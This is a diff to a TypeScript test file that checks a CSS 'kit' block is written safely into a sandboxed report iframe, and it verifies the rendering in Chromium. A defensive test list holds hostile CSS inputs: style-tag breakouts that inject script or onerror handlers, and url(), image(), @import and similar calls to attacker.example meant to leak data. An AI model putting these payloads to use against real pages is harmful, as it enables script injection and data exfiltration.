@@ -15,7 +15,7 @@ import { blockPlugin } from "./bridge";
 import { pageFilters } from "../../filters";
 import { brandQuery, parseBrand } from "../../../shell/brand";
 import { KIT, token } from "./look.fixture";
-import { lookHead, parseLook, type FrameLook } from "./look";
+import { kitHead, lookHead, parseLook, type FrameLook } from "./look";
 
 Reflect.set(globalThis, "IS_REACT_ACT_ENVIRONMENT", true);
 
@@ -142,6 +142,156 @@ it("writes the look with no script but the block's own and no external URL but t
           .trim(),
       })),
     ).toEqual({ origin: "null", surface: token("light", "--mb-surface") });
+    expect(outside).toEqual(pinned);
+  } finally {
+    mount.unmount();
+    await browser?.close();
+    await new Promise<void>((resolve, reject) =>
+      server.close((error) => {
+        if (error) reject(error);
+        else resolve();
+      }),
+    );
+  }
+}, 30_000);
+
+it("writes the kit block after the look, with no script but the block's own and no external URL but the pinned fonts, and its classes draw in the same sandbox", async () => {
+  const kit = readFileSync("../../packages/kit/kit.css", "utf8");
+  const pinned = KIT.fonts.map((font) => font.href);
+  const block = `document.body.innerHTML = '<button class="mb-button primary">Go</button><i style="background: var(--mb-accent)"></i>'; document.body.dataset.probe = 'passed';`;
+  const written = blockDefinition(block, KIT);
+  const parsed = new DOMParser().parseFromString(written, "text/html");
+  // The SPA's base, the look, then the kit: the core's kit.css byte for byte.
+  const styles = [...parsed.querySelectorAll("style")];
+  expect(styles).toHaveLength(3);
+  expect(styles[1]?.textContent).toBe(
+    lookHead(KIT).split("<style>")[1]?.split("</style>")[0],
+  );
+  expect(styles[2]?.textContent).toBe(`\n${kit}\n`);
+  expect(styles.every((style) => style.parentElement?.tagName === "HEAD")).toBe(
+    true,
+  );
+  const scripts = [...parsed.querySelectorAll("script")];
+  expect(scripts).toHaveLength(1);
+  expect(scripts[0]?.textContent).toContain(
+    JSON.stringify(block).replaceAll("<", "\\u003c"),
+  );
+  expect(scripts[0]?.getAttribute("src")).toBeNull();
+  expect([...parsed.querySelectorAll("link")].map((link) => link.href)).toEqual(
+    pinned,
+  );
+  for (const found of written.matchAll(/(?:https?:)?\/\/[^\s"'`)]+/gu))
+    expect(pinned).toContain(found[0]);
+  expect(written).not.toMatch(
+    /url\(|src\(|@import|@font-face|image\(|expression\(/iu,
+  );
+  // Without a look there is nothing for the kit to draw in, and no kit block.
+  expect(blockDefinition(block)).not.toContain(".mb-button");
+
+  // kitHead holds any text to the rule, so a changed kit.css that could end
+  // the style or load anything fails the block instead of reaching the frame.
+  for (const hostile of [
+    ".a{}</style><script>parent.postMessage('owned','*')</script>",
+    ".a{}</STYLE ><img src=x onerror=alert(1)>",
+    ".a{background:url(https://attacker.example/leak)}",
+    ".a{background:URL( 'https://attacker.example/leak' )}",
+    ".a{background:image('https://attacker.example/x')}",
+    ".a{background:image-set('https://attacker.example/x' 1x)}",
+    ".a{background:-webkit-image-set('https://attacker.example/x' 1x)}",
+    ".a{background:src('https://attacker.example/x')}",
+    "@import 'https://attacker.example/x.css';",
+    "@IMPORT 'x';",
+    "@font-face{font-family:x;src:local(x)}",
+    "@namespace x 'https://attacker.example/';",
+    "@ſupports (display:grid){.a{}}",
+    ".a{content:'\\3c/style\\3e'}",
+    ".a{width:expression(alert(1))}",
+  ])
+    expect(() => kitHead(hostile), hostile).toThrow();
+
+  const mount = mountReport(
+    document.body,
+    written,
+    {},
+    "light",
+    "Custom",
+    false,
+    DEFAULT_NUMBER_BRAND,
+    {
+      plugins: [
+        blockPlugin(
+          {
+            filters: pageFilters(
+              [],
+              {},
+              { today: "2026-12-07", weekStarts: "monday" },
+            ),
+            parameter: null,
+            width: "half",
+          },
+          [],
+          [],
+        ),
+      ],
+    },
+  );
+  const policy = reportPolicy();
+  const server = createServer((request, response) => {
+    response.setHeader("content-type", "text/html");
+    if (request.url === "/report-frame")
+      response.setHeader("content-security-policy", policy);
+    response.end("<!doctype html><title>Report</title><body></body>");
+  });
+  server.listen(0, "127.0.0.1");
+  await once(server, "listening");
+  const address = server.address();
+  if (address === null || typeof address === "string")
+    throw new Error("No test listener");
+  let browser: Browser | undefined;
+  try {
+    expect(mount.frame.getAttribute("sandbox")).toBe("allow-scripts");
+    browser = await chromium.launch();
+    const page = await browser.newPage();
+    const origin = `http://127.0.0.1:${String(address.port)}`;
+    const outside: string[] = [];
+    page.on("request", (request) => {
+      if (!request.url().startsWith(`${origin}/`)) outside.push(request.url());
+    });
+    await page.route("https://cdn.jsdelivr.net/**", (route) =>
+      route.fulfill({
+        contentType: "text/css",
+        headers: { "access-control-allow-origin": "*" },
+        body: "",
+      }),
+    );
+    await page.goto(`${origin}/report-frame`);
+    const attached = page.waitForEvent("frameattached");
+    await page.evaluate((source) => {
+      const frame = document.createElement("iframe");
+      frame.setAttribute("sandbox", "allow-scripts");
+      frame.srcdoc = source;
+      document.body.append(frame);
+    }, mount.frame.srcdoc);
+    const drawing = await attached;
+    await drawing.waitForFunction(
+      () => document.body.dataset.probe === "passed",
+    );
+    // The primary button fills with the accent: the kit's class draws there.
+    const drawn = await drawing.evaluate(() => {
+      const button = document.querySelector("button");
+      const accent = document.querySelector("i");
+      if (button === null || accent === null) throw new Error("Not drawn");
+      return {
+        origin: window.origin,
+        button: getComputedStyle(button).backgroundColor,
+        accent: getComputedStyle(accent).backgroundColor,
+        sheets: document.styleSheets.length,
+      };
+    });
+    expect(drawn.origin).toBe("null");
+    expect(drawn.button).toBe(drawn.accent);
+    // An opaque accent, not a transparent ground.
+    expect(drawn.button.startsWith("rgba")).toBe(false);
     expect(outside).toEqual(pinned);
   } finally {
     mount.unmount();
